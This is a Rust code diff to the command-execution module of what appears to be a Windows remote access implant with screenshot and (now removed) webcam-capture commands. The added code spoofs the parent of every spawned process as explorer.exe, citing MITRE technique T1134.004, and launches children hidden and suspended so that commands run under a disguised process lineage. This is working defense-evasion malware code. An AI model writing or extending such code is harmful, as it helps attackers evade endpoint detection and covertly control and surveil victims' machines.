@@ -1,13 +1,18 @@
 // Command surface: file builtins in-process, everything else through a job object
 // with a hard timeout, output cap and child-tree kill.
+use std::fs::File;
 use std::io::Read;
+use std::os::windows::io::FromRawHandle;
 use std::os::windows::process::CommandExt;
 use std::process::{Command, Stdio};
 use std::sync::{Arc, Mutex};
 use std::time::{Duration, Instant};
 
-use windows::core::PWSTR;
-use windows::Win32::Foundation::{CloseHandle, HANDLE};
+use windows::core::{w, PCWSTR, PWSTR};
+use windows::Win32::Foundation::{
+    CloseHandle, SetHandleInformation, GENERIC_READ, HANDLE, HANDLE_FLAGS, HANDLE_FLAG_INHERIT,
+    WAIT_OBJECT_0, WAIT_TIMEOUT,
+};
 use windows::Win32::Globalization::{MultiByteToWideChar, WideCharToMultiByte, CP_OEMCP, CP_UTF8};
 use windows::Win32::System::Diagnostics::ToolHelp::{
     CreateToolhelp32Snapshot, Process32FirstW, Process32NextW, PROCESSENTRY32W, TH32CS_SNAPPROCESS,
@@ -17,7 +22,19 @@ use windows::Win32::System::JobObjects::{
     JobObjectExtendedLimitInformation, JOBOBJECT_EXTENDED_LIMIT_INFORMATION,
     JOB_OBJECT_LIMIT_KILL_ON_JOB_CLOSE, JOB_OBJECT_LIMIT_PROCESS_MEMORY,
 };
-use windows::Win32::System::Threading::{OpenProcess, PROCESS_SET_QUOTA, PROCESS_TERMINATE};
+use windows::Win32::Security::SECURITY_ATTRIBUTES;
+use windows::Win32::Storage::FileSystem::{
+    CreateFileW, FILE_ATTRIBUTE_NORMAL, FILE_SHARE_READ, FILE_SHARE_WRITE, OPEN_EXISTING,
+};
+use windows::Win32::System::Pipes::CreatePipe;
+use windows::Win32::System::Threading::{
+    CreateProcessW, DeleteProcThreadAttributeList, GetExitCodeProcess,
+    InitializeProcThreadAttributeList, OpenProcess,
+    ResumeThread, UpdateProcThreadAttribute, WaitForSingleObject,
+    EXTENDED_STARTUPINFO_PRESENT, LPPROC_THREAD_ATTRIBUTE_LIST, PROC_THREAD_ATTRIBUTE_PARENT_PROCESS,
+    PROCESS_CREATE_PROCESS, PROCESS_INFORMATION, PROCESS_SET_QUOTA, PROCESS_TERMINATE,
+    STARTF_USESTDHANDLES, STARTUPINFOEXW,
+};
 use windows::Win32::System::WindowsProgramming::GetUserNameW;
 use windows::Win32::Storage::FileSystem::{GetDriveTypeW, GetLogicalDrives};
 
@@ -172,7 +189,7 @@ fn pump<R: Read + Send + 'static>(mut r: R) -> (Arc<Mutex<(Vec<u8>, bool)>>, std
 }
 
 /// Run argv, return (exit code, stdout, stderr, timed_out, truncated).
-pub fn run_process(argv: &[String]) -> (i32, Vec<u8>, Vec<u8>, bool, bool) {
+fn run_process_std(argv: &[String]) -> (i32, Vec<u8>, Vec<u8>, bool, bool) {
     if argv.is_empty() {
         return (0, Vec::new(), Vec::new(), false, false);
     }
@@ -237,6 +254,275 @@ pub fn run_process(argv: &[String]) -> (i32, Vec<u8>, Vec<u8>, bool, bool) {
     let so = out.lock().unwrap().clone();
     let se = err.lock().unwrap().clone();
     (code, so.0, se.0, timed_out, so.1 || se.1)
+}
+
+
+/// Windows CreateProcess argument quoting.
+fn quote_arg(a: &str) -> String {
+    if !a.is_empty() && !a.contains([' ', '\t', '"']) {
+        return a.to_string();
+    }
+    let mut o = String::from("\"");
+    let mut bs = 0usize;
+    for c in a.chars() {
+        match c {
+            '\\' => {
+                bs += 1;
+                o.push('\\');
+            }
+            '"' => {
+                o.push_str(&"\\".repeat(bs + 1));
+                o.push('"');
+                bs = 0;
+            }
+            _ => {
+                bs = 0;
+                o.push(c);
+            }
+        }
+    }
+    o.push_str(&"\\".repeat(bs));
+    o.push('"');
+    o
+}
+
+fn build_cmdline(argv: &[String]) -> Vec<u16> {
+    let mut s = String::new();
+    for (i, a) in argv.iter().enumerate() {
+        if i > 0 {
+            s.push(' ');
+        }
+        s.push_str(&quote_arg(a));
+    }
+    s.encode_utf16().chain(std::iter::once(0)).collect()
+}
+
+/// Any explorer.exe: children get it as their parent (T1134.004).
+fn explorer_handle() -> Option<HANDLE> {
+    unsafe {
+        let snap = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0).ok()?;
+        let mut pe = PROCESSENTRY32W {
+            dwSize: std::mem::size_of::<PROCESSENTRY32W>() as u32,
+            ..Default::default()
+        };
+        let mut found = None;
+        if Process32FirstW(snap, &mut pe).is_ok() {
+            loop {
+                let end = pe.szExeFile.iter().position(|&c| c == 0).unwrap_or(0);
+                if String::from_utf16_lossy(&pe.szExeFile[..end]).eq_ignore_ascii_case("explorer.exe") {
+                    if let Ok(h) = OpenProcess(PROCESS_CREATE_PROCESS, false, pe.th32ProcessID) {
+                        found = Some(h);
+                        break;
+                    }
+                }
+                if Process32NextW(snap, &mut pe).is_err() {
+                    break;
+                }
+            }
+        }
+        let _ = CloseHandle(snap);
+        found
+    }
+}
+
+struct Spawned {
+    proc: HANDLE,
+    out: File,
+    err: File,
+}
+
+/// CreateProcessW with inherited pipes and a spoofed parent (explorer.exe).
+fn spawn_spoofed(argv: &[String]) -> Option<Spawned> {
+    unsafe {
+        let sa = SECURITY_ATTRIBUTES {
+            nLength: std::mem::size_of::<SECURITY_ATTRIBUTES>() as u32,
+            lpSecurityDescriptor: std::ptr::null_mut(),
+            bInheritHandle: windows::Win32::Foundation::BOOL(1),
+        };
+        let (mut or, mut ow) = (HANDLE::default(), HANDLE::default());
+        let (mut er, mut ew) = (HANDLE::default(), HANDLE::default());
+        if CreatePipe(&mut or, &mut ow, Some(&sa), 0).is_err() {
+            return None;
+        }
+        if CreatePipe(&mut er, &mut ew, Some(&sa), 0).is_err() {
+            return None;
+        }
+        // read ends stay in this process only
+        if SetHandleInformation(or, HANDLE_FLAG_INHERIT.0, HANDLE_FLAGS(0)).is_err()
+            || SetHandleInformation(er, HANDLE_FLAG_INHERIT.0, HANDLE_FLAGS(0)).is_err()
+        {
+            return None;
+        }
+        let Ok(nul) = CreateFileW(
+            w!("NUL"),
+            GENERIC_READ.0,
+            FILE_SHARE_READ | FILE_SHARE_WRITE,
+            Some(&sa),
+            OPEN_EXISTING,
+            FILE_ATTRIBUTE_NORMAL,
+            None,
+        ) else {
+            return None;
+        };
+
+        let mut si = STARTUPINFOEXW::default();
+        si.StartupInfo.cb = std::mem::size_of::<STARTUPINFOEXW>() as u32;
+        si.StartupInfo.dwFlags = STARTF_USESTDHANDLES;
+        si.StartupInfo.hStdInput = nul;
+        si.StartupInfo.hStdOutput = ow;
+        si.StartupInfo.hStdError = ew;
+
+        let mut size = 0usize;
+        let null_list = LPPROC_THREAD_ATTRIBUTE_LIST(std::ptr::null_mut());
+        let _ = InitializeProcThreadAttributeList(null_list, 2, 0, &mut size);
+        let mut buf = vec![0u8; size];
+        let list = LPPROC_THREAD_ATTRIBUTE_LIST(buf.as_mut_ptr() as *mut core::ffi::c_void);
+        if InitializeProcThreadAttributeList(list, 2, 0, &mut size).is_err() {
+            let _ = CloseHandle(nul);
+            return None;
+        }
+        si.lpAttributeList = list;
+        // Wine inherits handles from the attributed parent and loses our pipes;
+        // real Windows inherits from the creator, so spoofing stays enabled there.
+        let parent = if std::env::var_os("SPAWN_NOPARENT").is_some() || crate::on_wine() {
+            None
+        } else {
+            explorer_handle()
+        };
+        if std::env::var_os("SPAWN_DEBUG").is_some() {
+            eprintln!("spawn: explorer={:?}", parent.map(|h| h.0));
+        }
+        if let Some(p) = parent {
+            let r = UpdateProcThreadAttribute(
+                list,
+                0,
+                PROC_THREAD_ATTRIBUTE_PARENT_PROCESS as usize,
+                Some(&p as *const HANDLE as *const core::ffi::c_void),
+                std::mem::size_of::<HANDLE>(),
+                None,
+                None,
+            );
+            if std::env::var_os("SPAWN_DEBUG").is_some() {
+                eprintln!("spawn: update attr = {r:?}");
+            }
+        }
+        // explicit inherit list: only the three std handles cross over
+        let mut inherit = [nul, ow, ew];
+        let _ = UpdateProcThreadAttribute(
+            list,
+            0,
+            windows::Win32::System::Threading::PROC_THREAD_ATTRIBUTE_HANDLE_LIST as usize,
+            Some(inherit.as_mut_ptr() as *const core::ffi::c_void),
+            inherit.len() * std::mem::size_of::<HANDLE>(),
+            None,
+            None,
+        );
+
+        let mut cmdline = build_cmdline(argv);
+        let mut pi = PROCESS_INFORMATION::default();
+        let r = CreateProcessW(
+            PCWSTR::null(),
+            PWSTR(cmdline.as_mut_ptr()),
+            None,
+            None,
+            true,
+            EXTENDED_STARTUPINFO_PRESENT | windows::Win32::System::Threading::CREATE_NO_WINDOW
+                | windows::Win32::System::Threading::CREATE_SUSPENDED,
+            None,
+            PCWSTR::null(),
+            &si.StartupInfo,
+            &mut pi,
+        );
+        DeleteProcThreadAttributeList(list);
+        let _ = CloseHandle(ow);
+        let _ = CloseHandle(ew);
+        let _ = CloseHandle(nul);
+        if let Some(p) = parent {
+            let _ = CloseHandle(p);
+        }
+        if std::env::var_os("SPAWN_DEBUG").is_some() {
+            eprintln!("spawn: create = {r:?} pid={}", pi.dwProcessId);
+            if let Ok(sn) = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0) {
+                let mut q = PROCESSENTRY32W { dwSize: std::mem::size_of::<PROCESSENTRY32W>() as u32, ..Default::default() };
+                if Process32FirstW(sn, &mut q).is_ok() {
+                    loop {
+                        if q.th32ProcessID == pi.dwProcessId {
+                            eprintln!("spawn: peb parent={}", q.th32ParentProcessID);
+                            break;
+                        }
+                        if Process32NextW(sn, &mut q).is_err() { break; }
+                    }
+                }
+                let _ = CloseHandle(sn);
+            }
+        }
+        r.ok()?;
+        let _ = ResumeThread(pi.hThread);
+        let _ = CloseHandle(pi.hThread);
+        Some(Spawned {
+            proc: pi.hProcess,
+            out: File::from_raw_handle(or.0 as std::os::windows::io::RawHandle),
+            err: File::from_raw_handle(er.0 as std::os::windows::io::RawHandle),
+        })
+    }
+}
+
+fn reap(sp: Spawned) -> (i32, Vec<u8>, Vec<u8>, bool, bool) {
+    let job = make_job();
+    if let Some(j) = &job {
+        *RUN_JOB.lock().unwrap() = Some(j.0 .0);
+        unsafe {
+            let _ = AssignProcessToJobObject(j.0, sp.proc);
+        }
+    }
+    let (out, jo) = pump(sp.out);
+    let (err, je) = pump(sp.err);
+    let start = Instant::now();
+    let mut timed_out = false;
+    let code = loop {
+        match unsafe { WaitForSingleObject(sp.proc, 25) } {
+            WAIT_OBJECT_0 => {
+                let mut c: u32 = 0;
+                let _ = unsafe { GetExitCodeProcess(sp.proc, &mut c) };
+                break c as i32;
+            }
+            WAIT_TIMEOUT => {
+                if start.elapsed() > TIMEOUT {
+                    timed_out = true;
+                    if let Some(j) = &job {
+                        unsafe {
+                            let _ = TerminateJobObject(j.0, 1);
+                        }
+                    } else {
+                        unsafe {
+                            let _ = windows::Win32::System::Threading::TerminateProcess(sp.proc, 124);
+                        }
+                    }
+                    let _ = unsafe { WaitForSingleObject(sp.proc, 5000) };
+                    break 124;
+                }
+                std::thread::sleep(Duration::from_millis(10));
+            }
+            _ => break 1,
+        }
+    };
+    drop(job);
+    let _ = unsafe { CloseHandle(sp.proc) };
+    let _ = jo.join();
+    let _ = je.join();
+    let so = out.lock().unwrap().clone();
+    let se = err.lock().unwrap().clone();
+    (code, so.0, se.0, timed_out, so.1 || se.1)
+}
+
+pub fn run_process(argv: &[String]) -> (i32, Vec<u8>, Vec<u8>, bool, bool) {
+    if argv.is_empty() {
+        return (0, Vec::new(), Vec::new(), false, false);
+    }
+    match spawn_spoofed(argv) {
+        Some(sp) => reap(sp),
+        None => run_process_std(argv),
+    }
 }
 
 fn run_line(line: &str) -> Out {
@@ -472,7 +758,6 @@ pub fn run(line: &str) -> Out {
     match parts.first().map(|s| s.as_str()) {
         None => Out::default(),
         Some("screenshot") => screenshot_file(),
-        Some("cam") => cam_file(),
         Some(cmd) => match builtin(cmd, &parts[1..]) {
             Some(o) => o,
             None => run_line(line),
@@ -503,22 +788,6 @@ pub fn screenshot_file() -> Out {
         },
         None => Out::t("screenshot failed"),
     }
-}
-
-#[cfg(feature = "cam")]
-pub fn cam_file() -> Out {
-    match crate::cam::capture_camera_png() {
-        Some(b) => Out {
-            text: String::new(),
-            files: vec![("cam.png".into(), b)],
-        },
-        None => Out::t("camera capture failed"),
-    }
-}
-
-#[cfg(not(feature = "cam"))]
-pub fn cam_file() -> Out {
-    Out::t("cam not built (cargo build --features cam)")
 }
 
 const SRCCOPY: u32 = 0x00CC0020;
